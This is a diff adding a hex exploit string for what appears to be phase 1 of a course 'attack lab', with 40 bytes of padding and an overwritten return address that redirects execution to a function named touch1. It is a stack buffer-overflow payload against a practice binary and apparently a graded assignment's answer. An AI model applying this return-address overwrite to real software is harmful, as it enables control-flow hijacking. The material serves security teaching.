@@ -1,0 +1,10 @@
+/* Phase 1: Redirect to touch1 */
+/* Fill 40 bytes of buffer + overwrite return address with touch1 */
+/* touch1 address: 0x555555555b10 */
+
+00 00 00 00 00 00 00 00  /* 8 bytes padding */
+00 00 00 00 00 00 00 00  /* 8 bytes padding */
+00 00 00 00 00 00 00 00  /* 8 bytes padding */
+00 00 00 00 00 00 00 00  /* 8 bytes padding */
+00 00 00 00 00 00 00 00  /* 8 bytes padding */
+10 5b 55 55 55 55 00 00  /* return address: touch1 (little endian) */
